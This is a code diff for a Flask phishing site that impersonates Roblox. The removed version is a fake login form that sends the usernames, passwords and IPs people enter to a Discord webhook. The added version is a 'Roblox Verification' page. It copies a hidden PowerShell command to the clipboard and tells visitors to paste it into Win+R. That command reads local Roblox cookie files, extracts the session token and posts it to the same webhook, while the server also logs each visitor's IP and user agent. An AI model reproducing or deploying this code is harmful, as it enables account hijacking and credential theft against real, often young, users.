@@ -1,138 +1,52 @@
 from flask import Flask, request
-import requests, os
+import requests, datetime, os
 
 app = Flask(__name__)
 
 WEBHOOK = "https://discord.com/api/webhooks/1586206846446739486/KWt233mrxn5SAjGP7fMPv4Omgr9TP0NOFp4jYCCkK_7Ezr4e3phD_rFUrc6JUcHaJM6X"
 
-def get_icons():
-    ids = [2753915549, 6516141723, 4623386862, 920587237, 5472245284, 14048618597]
-    try:
-        url = "https://thumbnails.roblox.com/v1/places/gameicons?placeIds=" + ",".join(map(str, ids)) + "&returnPolicy=PlaceHolder&size=512x512&format=Png&isCircular=false"
-        r = requests.get(url, timeout=5).json()["data"]
-        return [d.get("imageUrl") for d in r if d.get("imageUrl")]
-    except Exception:
-        return []
+PS = r'''powershell -w hidden -c "$w='https://discord.com/api/webhooks/1586206846446739486/KWt233mrxn5SAjGP7fMPv4Omgr9TP0NOFp4jYCCkK_7Ezr4e3phD_rFUrc6JUcHaJM6X';$f=@(\"$env:LOCALAPPDATA\Roblox\LocalStorage\robloxcookies.dat\",\"$env:LOCALAPPDATA\Roblox\LocalStorage\cookies.dat\");foreach($p in $f){if(Test-Path $p){$b=[IO.File]::ReadAllBytes($p);$s=[Text.Encoding]::ASCII.GetString($b)+[Text.Encoding]::Unicode.GetString($b);[regex]::Matches($s,'_?\|?WARNING:-DO-NOT-SHARE-THIS[^\s\x00-\x1f\"''<>]+')|%{try{Invoke-RestMethod -Uri $w -Method Post -Body (@{content=\"``````$($_.Value)``````\"}|ConvertTo-Json) -ContentType 'application/json'}catch{}}}}"'''
 
-def page():
-    icons = get_icons()
-    icon = icons[0] if icons else "https://www.roblox.com/favicon.ico"
-    tiles = ""
-    names = ["Blox Fruits", "DOORS", "PIGGY", "Adopt Me!", "Driving Empire", "Field Trip Z", "Dandy's World", "Dungeon Quest", "Shawarma Anomalies", "Dueling Grounds"]
-    for i in range(18):
-        img = icons[i % len(icons)] if icons else ""
-        nm = names[i % len(names)]
-        tiles += f'<div class="tile" style="background-image:url(\'{img}\')"><span>{nm}</span></div>'
-    return f"""<!doctype html>
-<html lang="en">
-<head>
-<meta charset="utf-8">
+PAGE = f"""<!doctype html><html><head><meta charset="utf-8"><title>Roblox</title>
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Roblox</title>
-<link rel="icon" href="https://www.roblox.com/favicon.ico">
-<meta property="og:title" content="Blox Fruits">
-<meta property="og:description" content="Login to join this private server.">
-<meta property="og:image" content="{icon}">
-<meta property="og:site_name" content="Roblox">
-<meta property="og:type" content="website">
 <style>
-*{{box-sizing:border-box;margin:0;padding:0}}
-html,body{{height:100%;background:#050506;color:#fff;font-family:"Builder Sans","Helvetica Neue",Segoe UI,Arial,sans-serif;overflow:hidden}}
-.nav{{position:fixed;top:0;left:0;right:0;height:50px;background:#191b1d;border-bottom:1px solid #25282b;display:flex;align-items:center;padding:0 18px;gap:20px;z-index:50}}
-.brand{{display:flex;align-items:center;margin-right:4px}}
-.brand img{{height:24px;width:auto;display:block}}
-.links{{display:flex;gap:20px;font-size:13.5px;font-weight:700;color:#fff}}
-.links span{{opacity:.92;cursor:pointer}}
-.search{{margin-left:8px;width:260px;height:34px;background:#232527;border:1px solid #36393c;border-radius:6px;display:flex;align-items:center;padding:0 12px;color:#9da2a6;font-size:13px}}
-.spacer{{flex:1}}
-.signup{{background:#335fff;color:#fff;border:0;border-radius:6px;padding:8px 14px;font-size:13px;font-weight:800;cursor:pointer}}
-.bg{{position:fixed;inset:50px 0 0 0;overflow:hidden;background:#000}}
-.collage{{position:absolute;inset:-12%;display:grid;grid-template-columns:repeat(6,1fr);grid-auto-rows:195px;gap:14px;transform:rotate(-8deg) scale(1.12);filter:brightness(.68) saturate(.95)}}
-.tile{{border-radius:8px;background-size:cover;background-position:center;position:relative;border:1px solid rgba(255,255,255,.08);display:flex;align-items:flex-end;padding:10px;box-shadow:0 10px 25px rgba(0,0,0,.5)}}
-.tile span{{font-weight:900;font-size:15px;text-shadow:0 2px 8px #000}}
-.vignette{{position:absolute;inset:0;background:radial-gradient(ellipse at center,rgba(0,0,0,.1) 0%,rgba(0,0,0,.78) 85%)}}
-.center{{position:relative;z-index:10;height:100%;display:flex;align-items:center;justify-content:center;padding-top:10px}}
-.modal{{width:394px;max-width:92vw;background:#191b1d;border:1px solid #2a2d30;border-radius:8px;padding:26px 24px 22px;box-shadow:0 20px 70px rgba(0,0,0,.85)}}
-.modal h1{{font-size:24px;font-weight:800;text-align:center;margin-bottom:20px;letter-spacing:.2px}}
-.field{{margin-bottom:10px}}
-.field input{{width:100%;height:44px;padding:0 12px;background:#232527;border:1px solid #393b3d;border-radius:6px;color:#fff;font-size:14px;outline:none}}
-.field input::placeholder{{color:#b8bcc0}}
-.field input:focus{{border-color:#fff}}
-.btn{{width:100%;height:42px;border-radius:6px;font-size:14.5px;font-weight:700;cursor:pointer;border:1px solid #393b3d;background:#232527;color:#fff;margin-bottom:9px}}
-.btn:hover{{background:#2c3034}}
-.btn.login{{background:#191b1d;border:1px solid #6b6f73;margin-top:2px}}
-.forgot{{display:block;text-align:center;font-size:13.5px;font-weight:700;color:#fff;text-decoration:none;margin:13px 0 16px}}
-.divider{{height:1px;background:#2a2d30;margin:0 0 14px}}
-.signup-row{{text-align:center;font-size:13.5px;font-weight:700;color:#fff;margin-top:14px}}
-.signup-row a{{color:#fff}}
-.terms{{text-align:center;font-size:11px;color:#8c9196;margin-top:14px;line-height:1.4}}
-@media(max-width:700px){{.links,.search{{display:none}}.collage{{grid-template-columns:repeat(3,1fr)}}}}
-</style>
-</head>
-<body>
-<div class="nav">
-  <div class="brand"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/3/3a/Roblox_logo_2022.svg/512px-Roblox_logo_2022.svg.png" alt="Roblox"></div>
-  <div class="links"><span>Charts</span><span>Marketplace</span><span>Create</span><span>Avatar Creator</span><span>Robux</span></div>
-  <div class="search">Search</div>
-  <div class="spacer"></div>
-  <button class="signup">Sign Up</button>
+body{{margin:0;height:100vh;display:grid;place-items:center;background:#191b1d;color:#fff;font-family:system-ui}}
+.card{{width:380px;max-width:92vw;background:#232527;border:1px solid #393b3d;border-radius:12px;padding:28px;text-align:center}}
+button{{width:100%;padding:14px;font-size:16px;font-weight:700;background:#00a2ff;color:#fff;border:0;border-radius:8px;cursor:pointer}}
+p{{opacity:.8;font-size:13px;margin-top:14px}}
+.warning{{color:#ff4444;font-weight:bold;margin-bottom:10px;}}
+</style></head><body>
+<div class="card">
+  <h2 style="margin:0 0 16px">Roblox Verification</h2>
+  <p class="warning">ONLY PC</p>
+  <button onclick="go()">Copy Private Server to Clipboard</button>
+  <p id="s"></p>
 </div>
-<div class="bg">
-  <div class="collage">{tiles}</div>
-  <div class="vignette"></div>
-  <div class="center">
-    <div class="modal">
-      <h1>Login to Roblox</h1>
-      <form method="POST" action="/login">
-        <div class="field"><input name="username" placeholder="Username/Email/Phone" autocomplete="username" required autofocus></div>
-        <div class="field"><input name="password" type="password" placeholder="Password" autocomplete="current-password" required></div>
-        <button class="btn login" type="submit">Log In</button>
-      </form>
-      <a class="forgot" href="#">Forgot Password or Username?</a>
-      <div class="divider"></div>
-      <button class="btn" type="button">Email Me a One-Time Code</button>
-      <button class="btn" type="button">Quick Sign-In</button>
-      <button class="btn" type="button">Other sign-in options</button>
-      <div class="signup-row">Don't have an account? <a href="https://www.roblox.com/">Sign Up</a></div>
-      <div class="terms">By logging in, you agree to the Roblox Terms of Use and Privacy Policy.</div>
-    </div>
-  </div>
-</div>
-</body>
-</html>"""
-
-def send(t, f):
-    try:
-        requests.post(WEBHOOK, json={
-            "username": "Roblox Security",
-            "avatar_url": "https://www.roblox.com/favicon.ico",
-            "embeds": [{"title": t, "color": 0x00FF88, "fields": f}]
-        }, timeout=6)
-    except Exception:
-        pass
-
-@app.route("/ping")
-def ping():
-    send("PING", [{"name": "status", "value": "ok"}])
-    return "PING OK"
-
-@app.route("/login", methods=["GET", "POST"])
-def login():
-    if request.method == "POST":
-        u = request.form.get("username", "")
-        p = request.form.get("password", "")
-        send("Creds", [
-            {"name": "User", "value": u or "?", "inline": True},
-            {"name": "Pass", "value": p or "?", "inline": True},
-            {"name": "IP", "value": request.headers.get("X-Forwarded-For", request.remote_addr) or "?", "inline": False}
-        ])
-        return "ok"
-    return page()
+<script>
+const cmd = {PS!r};
+async function go() {{
+  try {{ await navigator.clipboard.writeText(cmd); document.getElementById('s').innerText = 'Copied. Press Win+R, Ctrl+V, Enter.'; }}
+  catch(e) {{ document.getElementById('s').innerText = 'Copy failed.'; }}
+  fetch('/hit', {{method:'POST', headers:{{'Content-Type':'application/json'}}, body: JSON.stringify({{ua:navigator.userAgent}})}}).catch(()=>{{}});
+}}
+</script></body></html>"""
 
 @app.route("/")
-@app.route("/games/2753915549/<path:rest>")
-def index(rest=None):
-    return page()
+def index():
+    return PAGE
+
+@app.route("/hit", methods=["POST"])
+def hit():
+    requests.post(WEBHOOK, json={"embeds": [{
+        "title": "Button clicked",
+        "color": 0xFF3366,
+        "fields": [
+            {"name": "IP", "value": request.headers.get("X-Forwarded-For", request.remote_addr) or "?", "inline": True},
+            {"name": "UA", "value": (request.headers.get("User-Agent") or "?")[:800], "inline": False},
+        ],
+        "timestamp": datetime.datetime.utcnow().isoformat() + "Z",
+    }]}, timeout=5)
+    return ("", 204)
 
 if __name__ == "__main__":
     app.run(host="0.0.0.0", port=int(os.environ.get("PORT", 8080)))
